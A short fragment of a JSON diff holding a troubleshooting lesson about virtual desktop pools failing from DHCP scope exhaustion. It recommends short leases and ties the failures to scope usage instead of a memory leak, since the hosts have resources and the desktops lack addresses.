+   "lesson": "Short-lived machines with new MACs need short DHCP leases. When a pool's failures start earlier each day, look at scope usage and lease length.",
+   "topics": [
+    "DHCP",
+    "VDI"
+   ],
+   "near": {
+    "memory_leak": "The hosts have plenty of resources. The failing desktops have no IP address."
+   }
   }
  ]
 }
